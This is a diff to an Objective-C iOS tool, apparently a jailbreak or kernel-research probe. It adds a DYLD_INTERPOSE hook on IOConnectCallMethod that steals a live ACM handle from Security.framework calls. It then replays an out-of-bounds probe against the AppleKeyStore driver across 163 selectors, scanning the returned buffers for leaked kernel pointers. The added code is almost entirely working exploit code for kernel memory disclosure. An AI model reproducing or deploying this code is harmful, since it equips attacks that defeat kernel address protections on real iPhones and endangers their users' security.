@@ -18,6 +18,7 @@
 #import <CoreFoundation/CoreFoundation.h>
 #import <UIKit/UIKit.h>
 #import <dlfcn.h>
+#import <Security/Security.h>
 #import <mach/mach.h>
 #import <mach/mach_port.h>
 #import <IOKit/IOKitLib.h>
@@ -1242,6 +1243,183 @@ NSString *ModAKSOOBProbe(void) {
     return out;
 }
 
+// ---- capture a REAL ACM handle out of Security.framework's own calls -------
+// The OOB probe needs a valid 16-byte ACM handle; with a zero handle the driver
+// may reject the call before _LibSer_SEPControl_Deserialize is ever reached.
+// The public PoC solves this with DYLD_INTERPOSE, which works where fishhook
+// does not: interposing writes into __DATA,__interpose (a writable section of
+// our own binary) that dyld processes at image-load time, before the kernel
+// marks __DATA_CONST read-only - so no runtime write to a const page and no
+// SIGBUS.
+//
+// The hook is PASS-THROUGH unless g_aks_capture_armed is set, so it cannot
+// break anything else in the app.  Arming it around a Security.framework
+// operation captures (conn, handle) from a genuine in-process AKS call.
+typedef kern_return_t (*IOConnectCallMethod_fn)(
+    io_connect_t, uint32_t, const uint64_t *, uint32_t, const void *, size_t,
+    uint64_t *, uint32_t *, void *, size_t *);
+
+static volatile int g_aks_capture_armed = 0;
+static volatile int g_aks_capture_done  = 0;
+static io_connect_t g_aks_cap_conn = 0;
+static uint8_t      g_aks_cap_handle[16];
+
+static IOConnectCallMethod_fn aks_real_fn(void) {
+    static IOConnectCallMethod_fn fn = NULL;
+    if (!fn) fn = (IOConnectCallMethod_fn)dlsym(RTLD_NEXT, "IOConnectCallMethod");
+    return fn;
+}
+
+static kern_return_t my_IOConnectCallMethod(
+    io_connect_t conn, uint32_t sel,
+    const uint64_t *scalin, uint32_t scalin_cnt,
+    const void *structin, size_t structin_sz,
+    uint64_t *scalout, uint32_t *scalout_cnt,
+    void *structout, size_t *structout_sz)
+{
+    IOConnectCallMethod_fn fn = aks_real_fn();
+    if (!fn) return KERN_FAILURE;
+    if (g_aks_capture_armed && !g_aks_capture_done &&
+        structin && structin_sz >= 16) {
+        const uint8_t *hdr = (const uint8_t *)structin;
+        int nonzero = 0;
+        for (int k = 0; k < 16; k++) if (hdr[k]) { nonzero = 1; break; }
+        if (nonzero) {
+            g_aks_cap_conn = conn;
+            memcpy(g_aks_cap_handle, hdr, 16);
+            __asm__ __volatile__("dmb ish" ::: "memory");
+            g_aks_capture_done = 1;
+            AveLog([NSString stringWithFormat:@"    [aks-hook] handle captured "
+                   @"conn=%#x sel=%u", conn, sel]);
+        }
+    }
+    return fn(conn, sel, scalin, scalin_cnt, structin, structin_sz,
+              scalout, scalout_cnt, structout, structout_sz);
+}
+
+#ifndef DYLD_INTERPOSE
+#define DYLD_INTERPOSE(_replacement, _replacee)                            \
+    __attribute__((used)) static struct {                                  \
+        const void *replacement; const void *replacee; }                   \
+        _interpose_##_replacee __attribute__((section("__DATA,__interpose"))) = { \
+        (const void *)(unsigned long)&(_replacement),                      \
+        (const void *)(unsigned long)&(_replacee) };
+#endif
+
+DYLD_INTERPOSE(my_IOConnectCallMethod, IOConnectCallMethod)
+
+// ---- run the OOB probe with the captured handle ---------------------------
+// Phase 4 of the OOB work: if a real ACM handle was captured by the interposed
+// IOConnectCallMethod, replay the OOB probe with it.  Without a valid handle
+// the driver can reject the call before _LibSer_SEPControl_Deserialize runs,
+// which would make the probe report nothing for the wrong reason.
+NSString *ModAKSOOBCaptured(void) {
+    NSMutableString *out = [NSMutableString string];
+    if (!g_aks_capture_done || !g_aks_cap_conn) {
+        [out appendString:@"no ACM handle captured - run 'aks handle capture' "
+                   @"first (a Security.framework operation must make an "
+                   @"in-process AKS call)\n"];
+        return out;
+    }
+    io_connect_t c = (io_connect_t)g_aks_cap_conn;
+    NSMutableString *hh = [NSMutableString string];
+    for (int i = 0; i < 16; i++) [hh appendFormat:@"%02x", g_aks_cap_handle[i]];
+    [out appendFormat:@"replaying with captured handle %@ on conn=%#x\n",
+        hh, c];
+
+    static uint8_t outbuf[AKS_OUTBUF];
+    const uint32_t decls[] = {0x0800, 0x1000, 0x0400, 0x0200, 0x0100};
+    for (int di = 0; di < 5; di++) {
+        for (int sel = 1; sel <= 163; sel++) {
+            uint8_t msg[28];
+            aks_build_msg(msg, g_aks_cap_handle, 0, 0, decls[di]);
+            memset(outbuf, AKS_FILL, AKS_OUTBUF);
+            size_t outsz = AKS_OUTBUF;
+            uint64_t scalo[8] = {0};
+            uint32_t scaln = 8;
+            kern_return_t kr = IOConnectCallMethod(c, (uint32_t)sel,
+                                                   NULL, 0, msg, sizeof(msg),
+                                                   scalo, &scaln, outbuf, &outsz);
+            int nonfill = 0;
+            for (size_t i = 0; i < AKS_OUTBUF; i++) if (outbuf[i] != AKS_FILL) nonfill++;
+            if (nonfill == 0 && outsz == AKS_OUTBUF) continue;
+            [out appendFormat:@"  decl=%#06x sel=%3d kr=%#010x outsz=%zu nonfill=%d\n",
+                decls[di], sel, kr, outsz, nonfill];
+            for (size_t i = 0; i + 8 <= outsz && i + 8 <= AKS_OUTBUF; i += 8) {
+                uint64_t v = 0;
+                memcpy(&v, outbuf + i, 8);
+                if (aks_looks_like_kptr(v))
+                    [out appendFormat:@"    KPTR @+%04zx = %#018llx\n", i, v];
+            }
+        }
+    }
+    [out appendString:@"captured-handle replay done\n"];
+    return out;
+}
+
+// ---- arm the interpose around a Security.framework operation ---------------
+NSString *ModAKSHandleCapture(void) {
+    NSMutableString *out = [NSMutableString string];
+    g_aks_capture_armed = 1;
+    g_aks_capture_done  = 0;
+    g_aks_cap_conn      = 0;
+    memset(g_aks_cap_handle, 0, 16);
+    __asm__ __volatile__("dmb ish" ::: "memory");
+
+    // Drive a few Security.framework operations that reach AppleKeyStore
+    // in-process.  Generic keychain items route through securityd over XPC,
+    // so this tries the Secure Enclave path too and reports which one moved.
+    [out appendString:@"arming the interpose and driving Security.framework\n"];
+    NSData *tag = [NSData dataWithBytes:"aksprobe" length:8];
+    NSDictionary *delQ = @{(id)kSecClass: (id)kSecClassKey,
+                           (id)kSecAttrApplicationTag: tag};
+    SecItemDelete((__bridge CFDictionaryRef)delQ);
+    [out appendString:@"  SecItemDelete: done\n"];
+
+    CFErrorRef cfErr = NULL;
+    SecAccessControlRef acl = SecAccessControlCreateWithFlags(
+        kCFAllocatorDefault, kSecAttrAccessibleAfterFirstUnlock, 0, &cfErr);
+    if (acl) {
+        NSDictionary *attrs = @{
+            (id)kSecAttrKeyType:       (id)kSecAttrKeyTypeECSECPrimeRandom,
+            (id)kSecAttrKeySizeInBits: @256,
+            (id)kSecAttrTokenID:       (id)kSecAttrTokenIDSecureEnclave,
+            (id)kSecAttrAccessControl: (__bridge id)acl,
+            (id)kSecPrivateKeyAttrs: @{
+                (id)kSecAttrIsPermanent:    @YES,
+                (id)kSecAttrApplicationTag: tag,
+            },
+        };
+        SecKeyRef k = SecKeyCreateRandomKey((__bridge CFDictionaryRef)attrs, &cfErr);
+        if (k) {
+            [out appendString:@"  SecKeyCreateRandomKey (SE): OK\n"];
+            const uint8_t m[4] = {0xDE, 0xAD, 0xBE, 0xEF};
+            CFDataRef mr = CFDataCreate(NULL, m, sizeof m);
+            CFErrorRef e2 = NULL;
+            CFDataRef sig = SecKeyCreateSignature(k,
+                kSecKeyAlgorithmECDSASignatureMessageX962SHA256, mr, &e2);
+            if (sig) { [out appendString:@"  SecKeyCreateSignature (SE): OK\n"];
+                       CFRelease(sig); }
+            else [out appendString:@"  SecKeyCreateSignature (SE): failed "
+                             @"(no SE entitlement - expected for a sideloaded app)\n"];
+            CFRelease(mr); CFRelease(k);
+        } else {
+            NSString *d = cfErr ? [(__bridge NSError *)cfErr description] : @"?";
+            [out appendFormat:@"  SecKeyCreateRandomKey (SE): failed (%@)\n", d];
+        }
+        CFRelease(acl);
+    } else {
+        [out appendString:@"  SecAccessControlCreateWithFlags: failed\n"];
+    }
+
+    __asm__ __volatile__("dmb ish" ::: "memory");
+    g_aks_capture_armed = 0;
+    [out appendFormat:@"  capture_done=%d conn=%#x\n",
+        g_aks_capture_done, g_aks_cap_conn];
+    SecItemDelete((__bridge CFDictionaryRef)delQ);
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -1287,6 +1465,8 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"field probe"])          return ModFieldProbe();
     if ([name hasPrefix:@"jpeg geometry"])        return ModJPEGGeom();
     if ([name hasPrefix:@"aks oob"])             return ModAKSOOBProbe();
+    if ([name hasPrefix:@"aks captured"])        return ModAKSOOBCaptured();
+    if ([name hasPrefix:@"aks handle capture"])  return ModAKSHandleCapture();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
